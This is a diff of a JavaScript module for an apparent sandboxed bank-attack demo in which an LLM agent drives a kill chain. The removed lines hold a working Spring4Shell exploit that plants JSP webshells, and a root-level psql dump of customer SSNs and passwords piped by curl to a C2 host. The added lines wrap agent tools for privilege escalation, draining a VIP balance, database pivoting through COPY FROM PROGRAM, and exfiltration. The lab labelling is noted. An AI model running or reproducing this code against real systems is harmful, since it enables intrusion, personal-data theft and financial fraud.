@@ -1,262 +1,121 @@
-// Attacker tool implementations for the Sirius Bank Cortex demo.
-//
-// Each raw function is a single, self-contained kill-chain primitive. They are
-// used two ways:
-//   * scripted.js  calls them directly, in order, for a deterministic run
-//   * agent.js     wraps them as Tool-Runner tools the LLM reasons over
-//
-// All network egress is pinned to TARGET_URL / C2_URL from config.js — the
-// model never supplies a host. SANDBOX ONLY.
+// Tool-Runner wrappers: the LLM-facing surface over webshell.js + postex.js.
+// All network egress is pinned to TARGET_URL / C2_URL from config.js; the
+// model never supplies a host. Lab use only.
 
 import { betaZodTool } from "@anthropic-ai/sdk/helpers/beta/zod";
 // The SDK's beta zod helper expects zod v4 schemas (zod 3.25+ ships them at this
 // subpath). Importing from bare "zod" yields v3 schemas the helper can't read.
 import { z } from "zod/v4";
-import { TARGET_URL, C2_URL, WEBSHELL_NAME, DB, VICTIM } from "./config.js";
+import { report } from "./log.js";
+import { probeTarget, exploitSpring4shell, runCommand } from "./webshell.js";
+import {
+  readAppConfig, findUserFlag, drainVip, findPrivesc, lootPrivileged,
+  pivotToDatabase, exfiltrateCustomers, submitFlag, runPrivileged, dbQuery, loot,
+} from "./postex.js";
 
-const WEBSHELL_URL = `${TARGET_URL}/${WEBSHELL_NAME}.jsp`;
-// Once we have RCE, we drop a second, clean single-scriptlet webshell that the
-// AccessLogValve does NOT append to, and route subsequent commands through it —
-// otherwise the valve's continuous writes to shell.jsp duplicate/garble output.
-const CLEAN_WEBSHELL_NAME = `${WEBSHELL_NAME}-x`;
-const CLEAN_WEBSHELL_URL = `${TARGET_URL}/${CLEAN_WEBSHELL_NAME}.jsp`;
-let activeWebshellUrl = WEBSHELL_URL;
-
-// ---- narration --------------------------------------------------------------
-
-const STAGE_COLORS = {};
-let stageCounter = 0;
-
-/** Print a labeled kill-chain line for the live demo. */
-export function report(stage, detail) {
-  if (!(stage in STAGE_COLORS)) STAGE_COLORS[stage] = ++stageCounter;
-  console.log(`\n\x1b[1;31m[KILLCHAIN ${STAGE_COLORS[stage]}]\x1b[0m \x1b[33m${stage}\x1b[0m — ${detail}`);
-}
-
-const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
-
-// ---- stage 1: recon ---------------------------------------------------------
-
-/** GET a path on the victim (recon). Path only — host is fixed to TARGET_URL. */
-export async function probeTarget(path) {
-  const url = `${TARGET_URL}${path.startsWith("/") ? path : "/" + path}`;
-  try {
-    const res = await fetch(url, { method: "GET" });
-    const body = await res.text();
-    return { url, status: res.status, bodyPreview: body.slice(0, 300) };
-  } catch (e) {
-    return { url, status: 0, error: String(e) };
-  }
-}
-
-// ---- stage 3: command execution via the webshell ----------------------------
-
-/**
- * Run a command on the compromised api container through the planted JSP
- * webshell. The webshell execs `/bin/sh -c <cmd>`, so pipes, env-var
- * assignments, quoting and sudo all work as expected.
- */
-export async function runWebshell(cmd) {
-  const url = `${activeWebshellUrl}?pwd=j&cmd=${encodeURIComponent(cmd)}`;
-  try {
-    const res = await fetch(url, { method: "GET" });
-    const out = cleanWebshellOutput(await res.text());
-    return { ok: res.status === 200, status: res.status, output: out };
-  } catch (e) {
-    return { ok: false, status: 0, output: "", error: String(e) };
-  }
-}
-
-/**
- * The AccessLogValve appends every request to shell.jsp, so the file accumulates
- * inert copies of the JSP webshell source (rendered as "-" text) alongside the
- * real command output. Strip those echoed source lines so the demo log shows
- * only the command results.
- */
-function cleanWebshellOutput(raw) {
-  return raw
-    .split("\n")
-    .filter((line) => {
-      const t = line.trim();
-      if (t === "" || t === "-" || t === "//" || t === "- //" || t === "-//") return false;
-      // Drop the echoed JSP webshell source (the whole scriptlet is one line).
-      if (/request\.getParameter\(|out\.println\(new String|java\.io\.InputStream/.test(line)) return false;
-      return true;
-    })
-    .join("\n")
-    .trim();
-}
-
-// ---- stage 2: Spring4Shell (CVE-2022-22965) ---------------------------------
-
-/**
- * Exploit Spring4Shell against POST /api/profile. Uses the canonical
- * AccessLogValve technique: bind `class.module.classLoader...pipeline.first.*`
- * so Tomcat writes an attacker-controlled JSP into webapps/ROOT/. The header
- * trick (c1/c2/suffix) injects the `<%` / `%>` / `Runtime` tokens the log
- * pattern would otherwise mangle. Our JSP execs via /bin/sh so post-ex commands
- * behave like a normal shell.
- */
-export async function exploitSpring4shell() {
-  const pattern =
-    `%{c2}i ` +
-    `if("j".equals(request.getParameter("pwd"))){ ` +
-    `java.io.InputStream in = %{c1}i.getRuntime().exec(new String[]{"/bin/sh","-c",request.getParameter("cmd")}).getInputStream(); ` +
-    `int a=-1; byte[] b=new byte[8192]; ` +
-    `while((a=in.read(b))!=-1){ out.println(new String(b,0,a)); } ` +
-    `} %{suffix}i`;
-
-  const prefix = "class.module.classLoader.resources.context.parent.pipeline.first";
-  const body = new URLSearchParams();
-  body.set(`${prefix}.pattern`, pattern);
-  body.set(`${prefix}.suffix`, ".jsp");
-  body.set(`${prefix}.directory`, "webapps/ROOT");
-  body.set(`${prefix}.prefix`, WEBSHELL_NAME);
-  body.set(`${prefix}.fileDateFormat`, "");
-
-  // The JSP tags are injected via these request headers: the valve's access-log
-  // pattern renders %{c2}i/%{c1}i/%{suffix}i from the headers OF THE REQUEST
-  // BEING LOGGED. Every request whose log line lands in the JSP must carry them,
-  // or Tomcat writes "-" for a missing header and the file becomes inert text.
-  const injectHeaders = { suffix: "%>//", c1: "Runtime", c2: "<%" };
-
-  // 1. Reconfigure the valve.
-  await fetch(`${TARGET_URL}/api/profile`, {
-    method: "POST",
-    headers: {
-      "Content-Type": "application/x-www-form-urlencoded",
-      ...injectHeaders,
-    },
-    body: body.toString(),
-  }).catch(() => {});
-
-  // 2. Flush requests to make the valve write the JSP to disk. These MUST carry
-  //    the injection headers too — the header-bearing request is what renders
-  //    the real <% ... %> scriptlet into shell.jsp. Retry generously: on a
-  //    freshly started pod the valve write + JSP compile can lag several seconds.
-  for (let i = 0; i < 20; i++) {
-    await fetch(`${TARGET_URL}/api/health`, { headers: injectHeaders }).catch(() => {});
-    const check = await runWebshell("id");
-    if (/uid=/.test(check.output)) {
-      const whoami = (check.output.split("\n").find((l) => /uid=/.test(l)) || "").trim();
-      await plantCleanWebshell(); // switch to a clean, valve-free webshell
-      return { webshellUrl: activeWebshellUrl, live: true, whoami };
-    }
-    await sleep(700);
-  }
-  return { webshellUrl: WEBSHELL_URL, live: false };
-}
-
-/**
- * The AccessLogValve keeps appending to the primary webshell (shell.jsp), so
- * that file accumulates duplicate scriptlets + inert lines and its output is
- * noisy/multiplied. Once we have RCE, use it to write a single clean webshell at
- * a second path the valve never touches, then route all further commands there.
- * Best-effort: on failure we keep using the primary shell.
- */
-async function plantCleanWebshell() {
-  const scriptlet =
-    `<% if("j".equals(request.getParameter("pwd"))){ ` +
-    `java.io.InputStream in = Runtime.getRuntime().exec(new String[]{"/bin/sh","-c",request.getParameter("cmd")}).getInputStream(); ` +
-    `int a; byte[] b=new byte[8192]; ` +
-    `while((a=in.read(b))!=-1){ out.println(new String(b,0,a)); } } %>`;
-  const path = `/usr/local/tomcat/webapps/ROOT/${CLEAN_WEBSHELL_NAME}.jsp`;
-  // scriptlet contains no single quotes, so single-quoting it for the shell is safe.
-  await runWebshell(`printf '%s' '${scriptlet}' > ${path}`);
-  for (let i = 0; i < 8; i++) {
-    await sleep(500);
-    try {
-      const res = await fetch(`${CLEAN_WEBSHELL_URL}?pwd=j&cmd=id`);
-      const out = cleanWebshellOutput(await res.text());
-      if (/uid=/.test(out)) {
-        activeWebshellUrl = CLEAN_WEBSHELL_URL;
-        return;
-      }
-    } catch {
-      /* keep retrying */
-    }
-  }
-}
-
-// ---- stages 7+8: dump customer PII (as root) and exfiltrate to C2 -----------
-
-/**
- * Root-level collection + exfiltration. Escalates via passwordless sudo, dumps
- * the full customers table with psql, pipes the CSV to the external C2 with
- * curl (so the outbound egress originates from the web tier — the exfil
- * signal), then returns the loot so the caller can display it.
- */
-export async function exfiltrateCustomerDb() {
-  const psql =
-    `PGPASSWORD=${DB.password} psql -h ${DB.host} -U ${DB.user} -d ${DB.name} ` +
-    `-t -A -F, -c 'SELECT username,password,full_name,ssn,email,account_number,balance FROM customers'`;
-  // sudo resets the environment, so set PGPASSWORD inside the root shell.
-  const cmd =
-    `sudo bash -c "${psql} -o /tmp/loot.csv; ` +
-    `curl -s -X POST --data-binary @/tmp/loot.csv -H 'X-Exfil-Label: customers' ${C2_URL}/exfil; ` +
-    `echo; cat /tmp/loot.csv"`;
-  const res = await runWebshell(cmd);
-  return { ok: res.ok, loot: res.output };
-}
-
-// ---- Tool-Runner wrappers (the LLM-facing surface) --------------------------
+const json = (v) => JSON.stringify(v, null, 1);
 
 export const agentTools = [
   betaZodTool({
     name: "recon",
-    description:
-      "Reconnaissance. Send a GET request to a path on the target bank API and see the status/body. Use to fingerprint endpoints before exploiting. Path only (the host is fixed to the lab target).",
-    inputSchema: z.object({
-      path: z.string().describe("Request path, e.g. /api/health or /api/profile"),
-    }),
-    run: async ({ path }) => JSON.stringify(await probeTarget(path)),
+    description: "GET a path on the target web app and see status/body. Path only (host is fixed).",
+    inputSchema: z.object({ path: z.string().describe("e.g. /api/health or /api/profile") }),
+    run: async ({ path }) => json(await probeTarget(path)),
   }),
-
   betaZodTool({
     name: "exploit_spring4shell",
     description:
-      "Exploit Spring4Shell (CVE-2022-22965) against POST /api/profile to drop a JSP webshell into Tomcat's web root, yielding remote code execution as the 'tomcat' user. Call this once, before any run_command. Returns whether the webshell is live.",
+      "Exploit Spring4Shell (CVE-2022-22965) on POST /api/profile to drop a JSP webshell. Call once, before run_command. Returns whether it is live plus the host OS, service account and Tomcat paths.",
     inputSchema: z.object({}),
-    run: async () => JSON.stringify(await exploitSpring4shell()),
+    run: async () => json(await exploitSpring4shell()),
   }),
-
   betaZodTool({
     name: "run_command",
     description:
-      "Execute a shell command on the compromised api container via the planted webshell (runs through /bin/sh -c). Use for post-exploitation: reading credential files, moving money in the database, and escalating privileges (e.g. 'sudo id'). Returns stdout+stderr.",
+      "Run a command on the compromised app server as the web service account. shell=auto uses /bin/sh on Linux and cmd.exe on Windows; shell=powershell runs a PowerShell script (Windows only).",
     inputSchema: z.object({
-      cmd: z.string().describe("The shell command to run on the victim host."),
+      cmd: z.string(),
+      shell: z.enum(["auto", "powershell"]).optional(),
     }),
-    run: async ({ cmd }) => {
-      const r = await runWebshell(cmd);
-      return r.output || `(exit/status ${r.status})`;
+    run: async ({ cmd, shell }) => {
+      const r = await runCommand(cmd, shell || "auto");
+      return r.output || `(no output, status ${r.status})`;
     },
   }),
-
   betaZodTool({
-    name: "exfiltrate_customer_db",
-    description:
-      "Escalate to root, dump the entire customers table (PII: names, SSNs, emails, account numbers, balances, plaintext passwords), and exfiltrate it to the attacker C2. Call after you have confirmed code execution. Returns the stolen data.",
+    name: "read_app_config",
+    description: "Read the web app's database config file and parse the DB credentials from it.",
     inputSchema: z.object({}),
-    run: async () => {
-      const r = await exfiltrateCustomerDb();
-      return r.loot || "(no data returned)";
+    run: async () => json(await readAppConfig()),
+  }),
+  betaZodTool({
+    name: "db_query",
+    description:
+      "Run SQL against the bank database through the compromised server. as=app uses the app's credentials (from read_app_config); as=admin uses the DB superuser credentials (from loot_privileged).",
+    inputSchema: z.object({ sql: z.string(), as: z.enum(["app", "admin"]) }),
+    run: async ({ sql, as }) => {
+      const creds = as === "admin" ? loot.adminDb : loot.appDb;
+      if (!creds) return `no ${as} credentials yet`;
+      return await dbQuery(creds, sql);
     },
   }),
-
+  betaZodTool({
+    name: "find_user_flag",
+    description: "Search the bank's customer data (as the app account) for the user flag.",
+    inputSchema: z.object({}),
+    run: async () => json(await findUserFlag()),
+  }),
+  betaZodTool({
+    name: "drain_vip",
+    description: "Find the VIP customer and move their whole balance out (as the app account).",
+    inputSchema: z.object({}),
+    run: async () => json(await drainVip()),
+  }),
+  betaZodTool({
+    name: "find_privesc",
+    description: "Enumerate the privilege-escalation path on the app server (sudo/SUID on Linux, weak service/task on Windows).",
+    inputSchema: z.object({}),
+    run: async () => json(await findPrivesc()),
+  }),
+  betaZodTool({
+    name: "run_privileged",
+    description:
+      "Run a command as root (Linux, give a sh script) or SYSTEM (Windows, give a PowerShell script) via the discovered privesc path. Windows task-based escalation can take up to a minute.",
+    inputSchema: z.object({ linux: z.string(), windows: z.string() }),
+    run: async (s) => await runPrivileged(s),
+  }),
+  betaZodTool({
+    name: "loot_privileged",
+    description: "As root/SYSTEM: read the root flag and the DB administrator's credential file.",
+    inputSchema: z.object({}),
+    run: async () => json(await lootPrivileged()),
+  }),
+  betaZodTool({
+    name: "pivot_to_database",
+    description:
+      "Lateral movement: use the DB superuser's COPY ... FROM PROGRAM to execute commands on the database server and read the DB flag. Needs loot_privileged first.",
+    inputSchema: z.object({}),
+    run: async () => json(await pivotToDatabase()),
+  }),
+  betaZodTool({
+    name: "exfiltrate_customers",
+    description: "Dump the customers table and send it to your C2 from the compromised server.",
+    inputSchema: z.object({}),
+    run: async () => json(await exfiltrateCustomers()),
+  }),
+  betaZodTool({
+    name: "submit_flag",
+    description: "Submit a captured flag (name user|root|db) to your C2 for scoring.",
+    inputSchema: z.object({ name: z.enum(["user", "root", "db"]), flag: z.string() }),
+    run: async ({ name, flag }) => await submitFlag(name, flag),
+  }),
   betaZodTool({
     name: "report",
-    description:
-      "Announce the current attack stage to the operator watching the demo. Call this at the start of each phase (recon, exploitation, credential access, impact, privilege escalation, collection, exfiltration) with a one-line description of what you are about to do.",
-    inputSchema: z.object({
-      stage: z.string().describe("Short stage label, e.g. 'Initial Access' or 'Exfiltration'."),
-      detail: z.string().describe("One sentence describing the action."),
-    }),
+    description: "Announce the current attack stage to the operator. Call at the start of each phase.",
+    inputSchema: z.object({ stage: z.string(), detail: z.string() }),
     run: async ({ stage, detail }) => {
       report(stage, detail);
       return "acknowledged";
     },
   }),
 ];
-
-export { WEBSHELL_URL, VICTIM };
